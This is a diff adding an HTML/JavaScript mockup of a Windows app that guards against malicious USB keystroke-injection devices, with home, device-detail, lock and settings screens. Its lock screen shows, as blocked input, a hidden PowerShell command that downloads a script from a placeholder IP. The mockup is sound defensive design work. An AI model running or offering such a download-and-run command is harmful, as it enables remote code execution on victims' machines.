+  return '<svg width="16" height="16" viewBox="0 0 16 16"><circle cx="8" cy="8" r="6.6" fill="none" stroke="#85837C" stroke-width="1.6"/><circle cx="8" cy="8" r="2" fill="#85837C"/></svg>';
+}
+function V(kind,text){return `<span class="vm ${kind}"><i>${vmark(kind)}</i>${text}</span>`;}
+/* placeholders replaced by canvases after render */
+let PH=[],phn=0; function ph(fn,style=''){const id='ph'+(phn++);PH.push([id,fn]);return `<span id="${id}" style="display:inline-block;${style}"></span>`;}
+function chip(ic,label){return `<span class="chip">${ph(()=>icon(ic,1,'#C9C6BE'))}${label}</span>`;}
+
+function titlebar(state,active,showState){
+  const nav=['Home','Activity','Protection'].map(n=>`<a class="${n===active?'on':''}">${n}</a>`).join('');
+  const st=showState?`<div class="state">${showState}</div>`:'';
+  return `<div class="tb"><div class="mark">${ph(()=>mascot(state,16,2,false))}</div><div class="wm">${ph(()=>wordmark(2,state==='alarmed'?'alarmed':state==='asleep'?'asleep':state==='watching'?'watching':'calm'))}</div>
+  <nav>${nav}</nav>${st}
+  <div class="win"><i><svg width="10" height="10"><path d="M0 5.5h10"/></svg></i><i><svg width="10" height="10"><rect x=".5" y=".5" width="9" height="9"/></svg></i><i><svg width="10" height="10"><path d="M0 0l10 10M10 0 0 10"/></svg></i></div></div>`;
+}
+
+/* =====================================================================
+   FRAME A · Home, armed
+   ===================================================================== */
+function frameA(){return `
+${titlebar('calm','Home')}
+<div class="hero">
+  <div class="band" style="background:var(--calm-soft)"></div>
+  <div class="fade">${ph(()=>ditherFade(1280,24,'#172019',1,0))}</div>
+  <div class="floor">${ph(()=>floorGlow(144,20,'#8BE0A8',.4))}</div>
+  <div class="mascot">${ph(()=>mascot('calm',32,4))}</div>
+  <div class="copy">
+    <div class="h-display">You're protected.</div>
+    <div class="h-sub">4 devices plugged in. Three look fine, one is worth a glance.<br>Anything new waits 15 seconds before it can type.</div>
+    <div class="meta"><span>${I.check}Self-test passed 2 min ago</span><span>Keyboard Shield on</span><span>Started with Windows</span></div>
+  </div>
+  <div class="master"><div><b>Armed</b><small>Watching your USB ports</small></div><span class="tg lg on calm"></span></div>
+</div>
+
+<div style="position:absolute;left:64px;top:272px;width:768px">
+  <div style="display:flex;align-items:baseline"><div class="h2" style="flex:1">Plugged in<span class="count">4</span></div><a class="link" style="color:var(--muted)">Trusted devices ${I.chevR}</a></div>
+  <div class="rows">
+    <div class="row"><div class="tile">${ph(()=>icon('drive',2,'#C9C6BE',true))}</div>
+      <div class="nm"><b>VendorC ProductCode</b><span>Flash drive · E: · new, plugged in 2 min ago</span></div>
+      <div class="caps">${chip('disk','stores files')}</div>
+      <div class="v">${V('calm','Looks fine')}</div><span class="chev">${I.chevR}</span></div>
+    <div class="row hover"><div class="tile">${ph(()=>icon('network',2,'#C9C6BE',true))}</div>
+      <div class="nm"><b>Realtek USB GbE Family Controller</b><span>Network adapter · new today at 12:47 · allowed once</span></div>
+      <div class="caps">${chip('network','network')}</div>
+      <div class="v">${V('watch','Worth a glance')}</div><span class="chev">${I.chevR}</span></div>
+    <div class="row"><div class="tile">${ph(()=>icon('mouse',2,'#C9C6BE',true))}</div>
+      <div class="nm"><b>Logitech G502 HERO</b><span>Gaming mouse with programmable keys</span></div>
+      <div class="caps">${chip('mouse','clicks')}${chip('keyboard','types')}</div>
+      <div class="v">${V('calm','Trusted by you')}</div><span class="chev">${I.chevR}</span></div>
+    <div class="row"><div class="tile">${ph(()=>icon('dongle',2,'#C9C6BE',true))}</div>
+      <div class="nm"><b>Logitech USB Receiver</b><span>Keyboard and mouse receiver · here before you armed</span></div>
+      <div class="caps">${chip('mouse','clicks')}${chip('keyboard','types')}</div>
+      <div class="v">${V('known','Already here')}</div><span class="chev">${I.chevR}</span></div>
+  </div>
+  <div class="small faint" style="margin-top:18px;display:flex;gap:8px;align-items:center">${I.plus}3 built-in devices hidden (camera, Bluetooth, fingerprint reader) · <a class="link" style="color:var(--muted)">Show</a></div>
+</div>
+
+<div style="position:absolute;left:896px;top:272px;width:320px">
+  <div class="h2">Lately</div>
+  <div class="ev" style="margin-top:8px">
+    <div class="t">13:11</div><div class="d">Flash drive checked: it only stores files<small>VendorC ProductCode · E:</small></div>
+    <div class="t">13:11</div><div class="d">Held your keys for 15 s<small>26 keys kept back, typed like a person</small></div>
+    <div class="t">12:47</div><div class="d">You allowed a network adapter once<small>Realtek USB GbE · 0BDA:8153</small></div>
+    <div class="t">09:02</div><div class="d">Protection on<small>Started with Windows</small></div>
+  </div>
+  <a class="link" style="margin-top:10px">All activity ${I.arrowR}</a>
+
+  <div class="h2" style="margin-top:36px">Last hold</div>
+  <div class="small muted" style="margin-top:4px">13:11 · 15 s · 26 keys kept back, never delivered</div>
+  <div class="keys" style="margin-top:10px">hey can you send the<span class="kc">BKSP ×3</span>he deck</div>
+  <div style="margin-top:8px">${ph(()=>cadence(320,18,[0,140,250,390,520,600,760,880,990,1130,1260,1400,1490,1630,1720,1850,1990,2100,2210,2350,2480,2600,2750,2860,2990,3120],3200,'#A8A59D','#25252B'))}</div>
+  <div class="small faint" style="margin-top:6px;display:flex;justify-content:space-between"><span>median 121 ms between keys</span><span>kept in memory only</span></div>
+</div>
+`;}
+
+/* =====================================================================
+   FRAME B · G502 detail summary (trust)
+   ===================================================================== */
+function frameB(){return `
+${titlebar('calm','Home')}
+<div class="back">${I.back}Plugged in</div>
+<div style="position:absolute;left:64px;top:100px;right:64px;display:flex;gap:20px;align-items:center">
+  <div class="tile lg">${ph(()=>icon('mouse',3,'#D9D6CE',true))}</div>
+  <div style="flex:1">
+    <div style="font-size:26px;line-height:32px;font-weight:600">Logitech G502 HERO</div>
+    <div class="muted" style="font-size:14px;margin-top:2px">Gaming mouse with programmable keys · port 2 · plugged in since 09:02</div>
+  </div>
+  <div class="seg"><a class="on">Summary</a><a>Details</a></div>
+</div>
+
+<div style="position:absolute;left:64px;top:204px;width:664px">
+  <div style="display:flex;gap:12px;align-items:center"><span style="transform:scale(1.375);transform-origin:left center;display:inline-flex;margin-right:6px">${vmark('calm')}</span><div style="font-size:21px;line-height:28px;font-weight:600">It's fine, and it's yours.</div></div>
+  <p style="font-size:15px;line-height:24px;color:var(--muted);margin-top:10px;max-width:620px">This is a mouse with programmable keys. Those extra buttons show up to Windows as a small keyboard, so it <b style="color:var(--paper);font-weight:600">can type</b>. That's normal for gaming mice, and it's why it was held for 15 seconds the first time you plugged it in.</p>
+
+  <div class="h3" style="margin-top:28px">What it can do</div>
+  <div class="chips" style="margin-top:10px">
+    <span class="chip big">${ph(()=>icon('mouse',1,'#F2EFE7'))}Click</span>
+    <span class="chip big">${ph(()=>icon('keyboard',1,'#F2EFE7'))}Type <em>with its macro keys</em></span>
+  </div>
+  <div class="small faint" style="margin-top:10px">Can't use the network, open a serial port, store files or act like a CD.</div>
+
+  <div class="h3" style="margin-top:28px">Why we think so</div>
+  <div style="margin-top:6px;display:grid;grid-template-columns:28px 1fr auto 44px;column-gap:12px;row-gap:0;align-items:center;font-size:14px;line-height:20px">
+    <span style="font:600 14px var(--mono);color:var(--watch);padding:7px 0">+</span><span>It has a keyboard part (its programmable keys)</span><span class="mono faint" style="font-size:12px">HID 03/01/01</span><span class="mono" style="text-align:right;color:var(--watch)">+30</span>
+    <span style="font:600 14px var(--mono);color:var(--calm);padding:7px 0">−</span><span>Made by Logitech, and its name matches its ID</span><span class="mono faint" style="font-size:12px">046D:C08B</span><span class="mono" style="text-align:right;color:var(--calm)">−15</span>
+    <span style="font:600 14px var(--mono);color:var(--calm);padding:7px 0">−</span><span>It has its own serial number</span><span class="mono faint" style="font-size:12px">8D7A21503937</span><span class="mono" style="text-align:right;color:var(--calm)">−5</span>
+    <span style="font:600 14px var(--mono);color:var(--calm);padding:7px 0">−</span><span>No keys came from it during its first hold</span><span class="mono faint" style="font-size:12px">0 keys / 15 s</span><span class="mono" style="text-align:right;color:var(--calm)">−10</span>
+  </div>
+  <div style="display:flex;align-items:center;gap:12px;margin-top:12px;padding-top:12px;border-top:1px solid var(--line)">
+    <span class="small muted" style="flex:1">Risk score <b style="color:var(--paper);font-weight:600">0 of 100</b> · low, and you trust it</span>
+    <a class="link">All the technical details ${I.arrowR}</a>
+  </div>
+</div>
+
+<div style="position:absolute;left:792px;top:204px;width:424px">
+  <div class="panel">
+    <div style="display:flex;align-items:center;gap:10px">${V('calm','Trusted by you')}<span class="small faint" style="margin-left:auto">since Dec 12, 21:04</span></div>
+    <div class="h3" style="margin-top:14px;font-size:16px">Trusted devices skip the hold</div>
+    <div style="margin-top:10px;display:flex;flex-direction:column;gap:12px;font-size:13.5px;line-height:20px;color:var(--muted)">
+      <div style="display:flex;gap:10px"><span style="color:var(--paper)">${I.check}</span><span>Plugging it in won't pause your keyboard any more.</span></div>
+      <div style="display:flex;gap:10px"><span style="color:var(--paper)">${I.search}</span><span>We know it by its fingerprint, not its name. A lookalike that copies the name won't match.<br><span class="mono" style="font-size:12px;color:var(--faint)">046D:C08B · 8D7A21503937 · layout 3f9c…a1e0</span></span></div>
+      <div style="display:flex;gap:10px"><span style="color:var(--paper)">${ph(()=>icon('keyboard',1,'#F2EFE7'))}</span><span>The typing rules still watch it. If it ever types faster than a person, Windows locks.</span></div>
+    </div>
+    <div style="display:flex;gap:8px;margin-top:18px"><span class="btn sm">Stop trusting</span><span class="btn sm ghost">Why trust at all?</span></div>
+  </div>
+
+  <div class="h3" style="margin-top:28px">Its story</div>
+  <div class="ev" style="margin-top:4px;grid-template-columns:56px 1fr">
+    <div class="t">09:02</div><div class="d">Plugged in today, skipped the hold</div>
+    <div class="t">Dec 12</div><div class="d">You trusted it after its first hold<small>Held 15 s because it can type · 0 keys came through</small></div>
+  </div>
+</div>
+
+<div class="toast">${vmark('calm')}<div class="tx"><b>G502 HERO is trusted</b>It'll skip the hold from now on.</div><span class="btn sm">Undo</span></div>
+`;}
+
+/* =====================================================================
+   FRAME C · details expanded (flash drive)
+   ===================================================================== */
+function frameC(){return `
+${titlebar('calm','Home')}
+<div class="back">${I.back}Plugged in</div>
+<div style="position:absolute;left:64px;top:100px;right:64px;display:flex;gap:20px;align-items:center">
+  <div class="tile lg">${ph(()=>icon('drive',3,'#D9D6CE',true))}</div>
+  <div style="flex:1">
+    <div style="font-size:26px;line-height:32px;font-weight:600">VendorC ProductCode</div>
+    <div class="muted" style="font-size:14px;margin-top:2px;display:flex;gap:14px;align-items:center">${V('calm','Looks fine')}<span>Flash drive · E: · new, plugged in 13:11</span></div>
+  </div>
+  <div class="seg"><a>Summary</a><a class="on">Details</a></div>
+</div>
+
+<div class="idx" style="position:absolute;left:64px;top:204px;width:196px">
+  <a class="on">Identity</a>
+  <a>What Windows made <span>5</span></a>
+  <a>Descriptors <span>1 · 1 · 2</span></a>
+  <a>Drivers <span>4</span></a>
+  <a>Storage</a>
+  <a class="na">Network <span>none</span></a>
+  <a class="na">COM ports <span>none</span></a>
+  <a>All properties <span>52</span></a>
+  <a>Raw bytes <span>64 B</span></a>
+  <div style="height:1px;background:var(--line);margin:14px 0"></div>
+  <a style="justify-content:flex-start;gap:8px">${I.copy}Copy report</a>
+  <a style="justify-content:flex-start;gap:8px">${I.arrowR}Export JSON</a>
+</div>
+
+<div style="position:absolute;left:300px;top:204px;width:432px">
+  <div class="sec">
+    <div class="sec-h">${I.chevD}<span class="h3">Identity</span><span class="small faint">claims vs. facts</span></div>
+    <div class="kv">
+      <div class="k">Maker</div><div class="v"><span class="claim">"VendorC" <i>it says</i></span><span class="note">ID 346D has no registered name</span></div>
+      <div class="k">Product</div><div class="v"><span class="claim">"ProductCode" <i>it says</i></span></div>
+      <div class="k">VID : PID</div><div class="v">346D : 5678</div>
+      <div class="k">Serial</div><div class="v">FC134DFC01243 <span class="note">matches the disk serial</span></div>
+      <div class="k">USB</div><div class="v">2.00 <span class="note">High-Speed, 480 Mb/s</span></div>
+      <div class="k">Release</div><div class="v">1.00</div>
+      <div class="k">Class</div><div class="v">00 / 00 / 00 <span class="note">set per interface</span></div>
+      <div class="k">Port</div><div class="v">Port 3 on Hub 1</div>
+    </div>
+  </div>
+  <div class="sec">
+    <div class="sec-h">${I.chevD}<span class="h3">What Windows made</span><span class="small faint">5 nodes</span></div>
+    <div class="tree"><span class="k">USB device</span>   <span class="c">usbhub3 → </span>USBSTOR
+<span class="c">└</span> <span class="k">Disk</span>       <span class="c">disk → partmgr → </span>EhStorClass
+   <span class="c">└</span> <span class="k">Volume E:</span> <span class="c">volume → volsnap → </span>fvevol
+   <span class="c">└</span> <span class="k">WPD ×2</span>    <span class="c">WUDFRd</span></div>
+  </div>
+</div>
+
+<div style="position:absolute;left:784px;top:204px;width:432px">
+  <div class="sec">
+    <div class="sec-h">${I.chevD}<span class="h3">Descriptors</span><span class="small faint">config → interface → endpoints</span></div>
+    <div class="tree"><span class="k">Device</span>       <span class="c">USB 2.00 · EP0 64 B · 1 config</span>
+<span class="c">└</span> <span class="k">Config 1</span>   <span class="c">bus-powered · 200 mA · 1 interface</span>
+   <span class="c">└</span> <span class="k">If 0</span>     08/06/50 <span class="c">mass storage · SCSI · bulk-only</span>
+      <span class="c">├</span> <span class="k">EP 81</span>  IN  bulk 512 B
+      <span class="c">└</span> <span class="k">EP 02</span>  OUT bulk 512 B</div>
+  </div>
+  <div class="sec">
+    <div class="sec-h">${I.chevD}<span class="h3">Storage</span><span class="small faint">metadata only, files never opened</span></div>
+    <div class="kv">
+      <div class="k">SCSI identity</div><div class="v">VendorC · ProductCode · 1.00</div>
+      <div class="k">Capacity</div><div class="v">31,004,295,168 B <span class="note">28.9 GiB</span></div>
+      <div class="k">Partitions</div><div class="v">MBR · 1 partition · FAT32</div>
+      <div class="k">Volume</div><div class="v">E: "VC32" <span class="note">FAT32 · 2.1 GiB used</span></div>
+    </div>
+  </div>
+</div>
+
+<div style="position:absolute;left:300px;top:690px;width:916px">
+  <div class="collapsed">${I.chevR}<b>Drivers</b><span>usbhub3 · USBSTOR · disk · partmgr · volume · fvevol · WUDFRd</span></div>
+  <div class="collapsed">${I.chevR}<b>All properties <span class="faint" style="font-weight:400;margin-left:6px">52</span></b><span>DEVPKEY_Device_InstanceId, LocationPaths, Driver, ContainerId, …</span><span style="flex:none;display:flex;gap:6px;align-items:center;height:28px;padding:0 10px;border-radius:8px;background:var(--raised);color:var(--faint);width:180px">${I.search}Filter properties</span></div>
+</div>
+`;}
+
+/* =====================================================================
+   FRAME D · LOCKED takeover
+   ===================================================================== */
+function frameD(){return `
+<div style="position:absolute;inset:0;background:var(--alarm-ground)"></div>
+<div style="position:absolute;left:0;top:0;width:1280px;height:3px;background:var(--alarm)"></div>
+<div style="position:absolute;left:0;top:3px">${ph(()=>ditherFade(1280,24,'#B8463C',.32,0))}</div>
+
+<div style="position:absolute;left:96px;top:96px">${ph(()=>mascot('alarmed',32,4))}</div>
+<div style="position:absolute;left:88px;top:218px">${ph(()=>floorGlow(144,22,'#FF6F61',.5))}</div>
+
+<div style="position:absolute;left:96px;top:268px;width:560px">
+  <div style="font-size:34px;line-height:42px;font-weight:600;letter-spacing:-.3px">Something new is trying to type.</div>
+  <p style="font-size:16px;line-height:25px;color:#D8C9C4;margin-top:12px">Every key is on hold. <b style="color:var(--paper);font-weight:600">Unplug the device you just connected</b> and your keyboard comes right back.</p>
+
+  <div style="display:flex;gap:14px;align-items:center;margin-top:28px">
+    <div class="tile" style="background:#2A1817">${ph(()=>icon('chip',2,'#FF9A8F',true))}</div>
+    <div style="flex:1"><div style="font-weight:600;font-size:15px">USB Composite Device</div><div class="small" style="color:#B9A9A4">16D0:0753 · looks like a Digispark · port 2 · 13:42:07</div></div>
+    ${V('alarm','Danger')}
+  </div>
+
+  <div class="small" style="color:#B9A9A4;margin-top:28px;display:flex;justify-content:space-between"><span>It tried to type this. Nothing was delivered.</span><span>47 keys</span></div>
+  <div style="margin-top:8px;background:#211413;border-radius:12px;padding:12px 14px;font-family:var(--mono);font-size:14px;line-height:22px;color:var(--paper);white-space:nowrap;overflow:hidden"><span class="kc" style="background:#3A2321;color:#E9C9C4;margin-left:0">WIN + R</span> powershell -w hidden -c "iwr http://192.0.2.44/p.ps1 -us<span style="background:var(--alarm);color:var(--alarm);">_</span></div>
+  <div style="margin-top:12px;position:relative;height:16px">${ph(()=>{const [c,x]=cv(560,16);x.fillStyle='#3A2523';for(let i=0;i<47;i++){const p=Math.round(i*11.7+((i*37)%7));x.fillRect(p,4,2,10);}x.fillStyle='#FF6F61';for(let i=0;i<47;i++){x.fillRect(Math.round(i*0.28),0,1,16);}return c;})}</div>
+  <div class="small" style="color:#B9A9A4;margin-top:6px;display:flex;justify-content:space-between"><span><b style="color:var(--alarm);font-weight:600">Faster than a person</b> · 47 keys in 0.19 s, 4 ms apart</span><span>a person needs about 8 s</span></div>
+</div>
+
+<div style="position:absolute;left:760px;top:268px;width:424px">
+  <div style="font-size:15px;font-weight:600">If it's your new keyboard, type this code</div>
+  <div style="margin-top:20px;display:flex;gap:0;align-items:flex-end">${ph(()=>glyphs('482 917',7,'#F2EFE7',2,true,(k)=>k<2?'#7C6764':null))}</div>
+  <div style="margin-top:10px;display:flex;gap:0">${ph(()=>{const [c,x]=cv(424,6);const xs=[0,49,98,175,224,273];xs.forEach((p,k)=>{x.fillStyle=k<2?'#FF6F61':k===2?'#F2EFE7':'#3A2523';x.beginPath();x.roundRect(p,0,35,4,2);x.fill();});return c;})}</div>
+  <div class="small" style="color:#B9A9A4;margin-top:12px">2 of 6 typed. Just type, no need to click first.<br>Three wrong tries and you get a fresh code.</div>
+
+  <div style="height:1px;background:#2E1B1A;margin:32px 0"></div>
+
+  <div style="display:flex;align-items:baseline;gap:12px"><span style="font:400 44px/48px var(--num);color:var(--paper)">2:52</span><span style="color:#B9A9A4;font-size:14px">until Windows locks</span></div>
+  <div style="margin-top:14px">${ph(()=>dissolveBar(424,8,'#FF6F61',172/180))}</div>
+  <div class="small" style="color:#B9A9A4;margin-top:12px">If it's still plugged in at 3:00, Windows locks. Sign back in and this screen comes back with a new code.</div>
+</div>
+
+<div style="position:absolute;left:0;bottom:0;width:1280px;height:72px;border-top:1px solid #2E1B1A;display:flex;align-items:center;padding:0 96px;gap:28px;font-size:13.5px;color:#B9A9A4">
+  <span><b style="color:var(--paper);font-weight:600">Ctrl + Alt + Del</b> always works.</span>
+  <span>Clicking can't unlock this: a BadUSB can be a mouse too.</span>
+  <span style="margin-left:auto" class="btn sm" style="background:#2A1817">${I.speaker}Mute alarm</span>
+</div>
+`;}
+
+/* =====================================================================
+   FRAME E · Protection & settings
+   ===================================================================== */
+function frameE(){return `
+${titlebar('calm','Protection',`${vmark('calm')}<span style="color:var(--calm)">Armed</span>`)}
+<div style="position:absolute;left:64px;top:80px;width:1152px;display:flex;align-items:flex-end">
+  <div style="flex:1"><div style="font-size:26px;line-height:32px;font-weight:600">Protection</div>
+  <div class="muted" style="font-size:14px;margin-top:4px">Layers stack. The first one works today without admin rights; the rest are on the way.</div></div>
+</div>
+
+<div style="position:absolute;left:64px;top:160px;width:560px">
+  <div class="layer">
+    <div class="tile">${ph(()=>icon('keyboard',2,'#F2EFE7',true))}</div>
+    <div class="nm"><b>Keyboard Shield <span class="pill calm">On</span></b><span class="d">Holds every key for 15 s when anything new is plugged in. Locks the keyboard if a new keyboard appears.</span></div>
+    <span class="tg on" style="margin-top:12px"></span>
+  </div>
+  <div class="layer">
+    <div class="tile">${ph(()=>icon('disk',2,'#F2EFE7',true))}</div>
+    <div class="nm"><b>Storage hardening <span class="pill watch">Partly on</span></b><span class="d">AutoPlay is off for you. Blocking AutoRun and running programs from USB sticks needs admin.</span>
+      <div style="margin-top:10px;display:flex;gap:8px"><span class="btn sm">Turn on the rest…</span><span class="small faint" style="line-height:30px">asks for admin once</span></div></div>
+    <span class="tg on" style="margin-top:12px"></span>
+  </div>
+  <div class="layer off">
+    <div class="tile" style="background:var(--raised)">${ph(()=>icon('gate',2,'#85837C',true))}</div>
+    <div class="nm"><b>Quarantine Gate <span class="pill soon">Coming soon · needs admin</span></b><span class="d">New devices get no drivers at all until you say yes. Not built yet.</span></div>
+    <span class="tg dis" style="margin-top:12px"></span>
+  </div>
+  <div class="layer off">
+    <div class="tile" style="background:var(--raised)">${ph(()=>icon('sandbox',2,'#85837C',true))}</div>
+    <div class="nm"><b>Sandbox Reader <span class="pill soon">Coming soon · needs admin</span></b><span class="d">Look inside a USB stick from a sealed virtual machine, never mounted by Windows. Not built yet.</span></div>
+    <span class="tg dis" style="margin-top:12px"></span>
+  </div>
+
+  <div class="h3" style="margin-top:28px;display:flex;align-items:center">Trusted devices<span class="count">2</span><span style="margin-left:auto;font-size:13px" class="link">Add from plugged-in ${I.chevR}</span></div>
+  <div style="margin-top:6px">
+    <div class="set" style="min-height:44px"><div class="tile" style="width:32px;height:32px;border-radius:9px">${ph(()=>icon('mouse',1,'#C9C6BE'))}</div><div class="lbl"><b>Logitech G502 HERO</b></div><span class="mono faint" style="font-size:12px">046D:C08B · 8D7A…3937</span><span class="btn sm ghost">Remove</span></div>
+    <div class="set" style="min-height:44px"><div class="tile" style="width:32px;height:32px;border-radius:9px">${ph(()=>icon('keyboard',1,'#C9C6BE'))}</div><div class="lbl"><b>Keychron K2</b></div><span class="mono faint" style="font-size:12px">05AC:024F · no serial</span><span class="btn sm ghost">Remove</span></div>
+  </div>
+</div>
+
+<div style="position:absolute;left:688px;top:160px;width:528px">
+  <div class="h3">Holding and locking</div>
+  <div class="set"><div class="lbl"><b>Hold keys after a new device</b><span>Gives you time to see what it is before it can type.</span></div><span class="step"><i>−</i><b>15 s</b><i>+</i></span></div>
+  <div class="set"><div class="lbl"><b>Lock Windows after</b><span>If a new keyboard is still plugged in and no code was typed.</span></div><span class="step"><i>−</i><b>3:00</b><i>+</i></span></div>
+
+  <div class="h3" style="margin-top:22px">Typing rules</div>
+  <div class="set"><div class="lbl"><b>Faster than a person <span class="faint mono" style="font-weight:400;font-size:12px;margin-left:4px">R1</span></b><span>Keys arrive quicker than fingers can press them.</span></div><span class="tg on"></span></div>
+  <div class="set"><div class="lbl"><b>Machine-regular rhythm <span class="faint mono" style="font-weight:400;font-size:12px;margin-left:4px">R2</span></b><span>Gaps between keys are too even to be human.</span></div><span class="tg on"></span></div>
+  <div class="set"><div class="lbl"><b>Released faster than a finger <span class="faint mono" style="font-weight:400;font-size:12px;margin-left:4px">R3</span></b><span>Each key goes up almost the instant it goes down.</span></div><span class="tg on"></span></div>
+  <div class="set"><div class="lbl"><b>Lock Windows if a trusted keyboard breaks a rule</b><span>Your own keyboards are watched too.</span></div><span class="tg on"></span></div>
+
+  <div class="h3" style="margin-top:22px">App</div>
+  <div class="set" style="min-height:44px"><div class="lbl"><b>Start with Windows</b></div><span class="tg on"></span></div>
+  <div class="set" style="min-height:44px"><div class="lbl"><b>Close to the tray</b></div><span class="tg on"></span></div>
+  <div class="set" style="min-height:44px"><div class="lbl"><b>Sounds</b></div><span class="tg"></span></div>
+</div>
+
+<div style="position:absolute;left:64px;bottom:24px;display:flex;gap:10px;align-items:center" class="small muted">${vmark('calm')}<span>Self-test passed 2 min ago: hook answers in 0.04 ms, device watcher alive, log writable.</span><a class="link">Run again</a></div>
+`;}
+
+/* =====================================================================
+   SHEET L · logo + mascot states
+   ===================================================================== */
+function frameL(){
+  const st=['calm','watching','alarmed','asleep','wink'];
+  const names={calm:'calm · armed, all fine',watching:'watching · holding 15 s / worth a glance',alarmed:'alarmed · locked / danger',asleep:'asleep · protection off',wink:'wink · brand, about, first run'};
+  return `
+<div style="position:absolute;left:64px;top:56px;display:flex;align-items:center;gap:28px">
+  ${ph(()=>mascot('wink',32,5))}
+  <div>${ph(()=>wordmark(6,'calm',true))}<div class="muted" style="margin-top:14px;font-size:15px">It takes one to know one. A little plug with horns and a halo.</div></div>
+</div>
+<div style="position:absolute;left:64px;top:270px;display:flex;gap:44px">
+  ${st.map(s=>`<div style="width:180px">${ph(()=>mascot(s,32,4))}<div class="small muted" style="margin-top:10px">${names[s]}</div></div>`).join('')}
+</div>
+<div style="position:absolute;left:64px;top:470px;display:flex;gap:44px;align-items:flex-end">
+  ${st.map(s=>`<div style="width:180px;display:flex;gap:16px;align-items:flex-end">${ph(()=>mascot(s,16,1,false))}${ph(()=>mascot(s,16,2,false))}${ph(()=>mascot(s,16,3,false))}</div>`).join('')}
+</div>
+<div class="small faint" style="position:absolute;left:64px;top:530px">16×16 at 1×, 2×, 3× (tray 16 / 32 / 48)</div>
+<div style="position:absolute;left:64px;top:580px;display:flex;gap:40px;align-items:center">
+  <div style="background:#F3F3F3;padding:10px 14px;border-radius:8px;display:flex;gap:14px">${st.map(s=>ph(()=>mascot(s,16,1,false,true))).join('')}</div>
+  <div style="background:#202020;padding:10px 14px;border-radius:8px;display:flex;gap:14px">${st.map(s=>ph(()=>mascot(s,16,1,false))).join('')}</div>
+  <div>${ph(()=>wordmark(2,'calm'))}</div>
+  <div>${ph(()=>wordmark(3,'watching'))}</div>
+  <div>${ph(()=>wordmark(3,'alarmed'))}</div>
+</div>
+<div class="small faint" style="position:absolute;left:64px;top:640px">taskbar light / dark at 16 px · wordmark at 2 and 3 px per pixel, USB takes the state colour</div>
+`;}
+
+const FR={A:frameA,B:frameB,C:frameC,D:frameD,E:frameE,L:frameL};
+const Q=new URLSearchParams(location.search); const SOLO=Q.get('frame');
+if(SOLO){document.body.classList.add('solo');document.getElementById('sheetTitle').remove();}
+for(const k in FR){const el=document.getElementById(k); if(SOLO&&SOLO!==k){el.remove();continue;} el.innerHTML=FR[k]();}
+for(const [id,fn] of PH){const el=document.getElementById(id); if(el){el.appendChild(fn());}}
+</script>
+</body>
+</html>
